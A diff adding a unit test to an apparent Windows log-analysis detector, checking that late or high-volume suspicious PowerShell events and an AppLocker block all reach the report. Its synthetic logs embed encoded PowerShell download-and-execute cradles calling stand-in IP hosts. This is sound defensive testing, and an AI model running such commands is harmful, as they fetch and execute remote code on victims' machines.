@@ -130,6 +130,84 @@ class WinMatchTest(unittest.TestCase):
         self.assertIn("curl https://cdn.example.org/p.sh", f_unix.get("decoded_command", ""))
         self.assertIn("decoded:", line_unix)
 
+    def test_high_severity_command_in_session_5001_and_as_51st_command_both_reach_report(self):
+        """No silent numeric caps in win_match: a high-severity PowerShell command in session 5,001,
+        a 51st high-severity command inside a busy session, and an AppLocker block on execution 205
+        of a routine template MUST all reach the report with zero dropped evidence."""
+        import base64
+
+        b64_late = base64.b64encode(
+            "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.77/late5001.ps1')".encode("utf-16le")
+        ).decode("ascii")
+        b64_51st = base64.b64encode(
+            "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.88/cmd51.ps1')".encode("utf-16le")
+        ).decode("ascii")
+
+        def _stream():
+            t = 1700000000.0
+            # 1. 5,000 benign PowerShell sessions (0x10001 .. 0x11388)
+            for i in range(5000):
+                lid = hex(0x10001 + i)
+                yield ("win", t + i, "ws01.example",
+                       f"EventID=4624 Computer=ws01.example TargetUserName=svc{i % 20} TargetLogonId={lid} LogonType=3 IpAddress=192.0.2.10", "")
+                yield ("win", t + i + 0.1, "ws01.example",
+                       f"EventID=4688 Computer=ws01.example SubjectUserName=svc{i % 20} SubjectLogonId={lid} NewProcessId={hex(1000 + i)} "
+                       f"NewProcessName='C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe' "
+                       f"CommandLine='powershell.exe -NoP -Command Get-Date {i}'", "")
+
+            # 2. Session 5,001 (0x20001): high-severity attacker command
+            yield ("win", t + 6000, "ws01.example",
+                   "EventID=4624 Computer=ws01.example TargetUserName=lateuser TargetLogonId=0x20001 LogonType=3 IpAddress=203.0.113.77", "")
+            yield ("win", t + 6001, "ws01.example",
+                   "EventID=4688 Computer=ws01.example SubjectUserName=lateuser SubjectLogonId=0x20001 NewProcessId=0x9001 "
+                   "NewProcessName='C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe' "
+                   f"CommandLine='powershell.exe -NoP -W Hidden -Enc {b64_late}'", "")
+
+            # 3. Busy session (0x30001): 50 benign commands followed by 51st high-severity command
+            yield ("win", t + 7000, "ws01.example",
+                   "EventID=4624 Computer=ws01.example TargetUserName=busyuser TargetLogonId=0x30001 LogonType=3 IpAddress=203.0.113.88", "")
+            for j in range(50):
+                yield ("win", t + 7001 + j, "ws01.example",
+                       f"EventID=4688 Computer=ws01.example SubjectUserName=busyuser SubjectLogonId=0x30001 NewProcessId={hex(20000 + j)} "
+                       f"NewProcessName='C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe' "
+                       f"CommandLine='powershell.exe -NoP -Command Write-Output step-{j}'", "")
+            yield ("win", t + 7060, "ws01.example",
+                   "EventID=4688 Computer=ws01.example SubjectUserName=busyuser SubjectLogonId=0x30001 NewProcessId=0x9051 "
+                   "NewProcessName='C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe' "
+                   f"CommandLine='powershell.exe -NoP -W Hidden -Enc {b64_51st}'", "")
+
+            # 4. 205 executions of a routine template where execution #205 matches an AppLocker 8004 block
+            for k in range(205):
+                pid_hex = hex(30000 + k)
+                yield ("win", t + 8000 + k, "ws02.example",
+                       f"EventID=4688 Computer=ws02.example SubjectUserName=ops SubjectLogonId=0x40001 NewProcessId={pid_hex} "
+                       f"NewProcessName='C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe' "
+                       f"CommandLine='powershell.exe -NoP -File C:\\Scripts\\sync.ps1 -Run {1000 + k}'", "")
+            yield ("win", t + 8204, "ws02.example",
+                   f"EventID=8004 Computer=ws02.example PolicyName=SCRIPT ProcessId={30000 + 204} "
+                   "FullFilePath='C:\\Scripts\\sync.ps1' FileHash=deadbeef", "")
+
+        res = win_match.match_windows_logs(raw_events=_stream())
+        chains_by_lid = {c["logon_id"]: c for c in res["logon_chains"]}
+
+        self.assertIn("0x20001", chains_by_lid, "session 5,001 was silently dropped from logon_chains!")
+        self.assertEqual(chains_by_lid["0x20001"]["max_sev"], "high")
+        self.assertTrue(any("late5001.ps1" in e["effective_text"] for e in chains_by_lid["0x20001"]["executions"]))
+
+        self.assertIn("0x30001", chains_by_lid, "busy session missing from logon_chains!")
+        self.assertEqual(chains_by_lid["0x30001"]["execution_count"], 51)
+        self.assertEqual(chains_by_lid["0x30001"]["max_sev"], "high")
+        self.assertTrue(
+            any("cmd51.ps1" in e["effective_text"] for e in chains_by_lid["0x30001"]["executions"]),
+            "51st command in busy session was silently dropped!",
+        )
+
+        sync_groups = [g for g in res["powershell_groups"] if "sync.ps1" in (g.get("sample_cmd") or "")]
+        self.assertEqual(len(sync_groups), 1)
+        self.assertTrue(sync_groups[0]["applocker_blocked"], "AppLocker block on 205th execution was silently dropped!")
+        self.assertEqual(res["coverage"]["skipped"], 0)
+        self.assertEqual(res["coverage"]["status"], "complete")
+
 
 if __name__ == "__main__":
     unittest.main()
